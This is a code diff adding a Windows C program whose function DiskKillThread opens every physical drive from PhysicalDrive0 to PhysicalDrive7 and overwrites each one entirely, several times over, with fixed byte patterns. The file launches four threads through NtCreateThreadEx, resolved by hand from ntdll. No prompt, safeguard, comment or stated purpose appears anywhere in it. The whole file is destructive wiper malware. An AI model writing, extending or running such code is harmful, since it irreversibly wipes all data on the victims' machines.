@@ -1,0 +1,66 @@
+#include <windows.h>
+#include <stdio.h>
+#include <winioctl.h>
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+
+fnNtCreateThreadEx pNCTE;
+
+DWORD WINAPI DiskKillThread(LPVOID lpParam) {
+    for (int disk = 0; disk < 8; disk++) {
+        char path[64];
+        snprintf(path, 64, "\\\\.\\PhysicalDrive%d", disk);
+        HANDLE h = CreateFileA(path, GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+        if (h == INVALID_HANDLE_VALUE) continue;
+        
+        DISK_GEOMETRY geom;
+        DWORD ret;
+        DeviceIoControl(h, IOCTL_DISK_GET_DRIVE_GEOMETRY, NULL, 0, &geom, sizeof(geom), &ret, NULL);
+        DWORD64 total = geom.Cylinders.QuadPart * geom.TracksPerCylinder * geom.SectorsPerTrack * geom.BytesPerSector;
+        
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 4194304, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(buf, 0xFF, 4194304);
+        
+        DWORD64 written = 0;
+        while (written < total) {
+            DWORD w;
+            WriteFile(h, buf, 4194304, &w, NULL);
+            written += w;
+        }
+        
+        memset(buf, 0x00, 4194304);
+        SetFilePointer(h, 0, NULL, FILE_BEGIN);
+        written = 0;
+        while (written < total) {
+            DWORD w;
+            WriteFile(h, buf, 4194304, &w, NULL);
+            written += w;
+        }
+        
+        for (int p = 0; p < 5; p++) {
+            SetFilePointer(h, 0, NULL, FILE_BEGIN);
+            for (int i = 0; i < 256; i++) {
+                memset(buf, i, 4194304);
+                DWORD w;
+                WriteFile(h, buf, 4194304, &w, NULL);
+            }
+        }
+        
+        VirtualFree(buf, 0, MEM_RELEASE);
+        CloseHandle(h);
+    }
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    
+    HANDLE hThreads[4];
+    for (int i = 0; i < 4; i++) {
+        pNCTE(&hThreads[i], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), DiskKillThread, NULL, 0, 0, 0, 0, NULL);
+    }
+    
+    WaitForSingleObject(GetCurrentThread(), INFINITE);
+    return 0;
+}
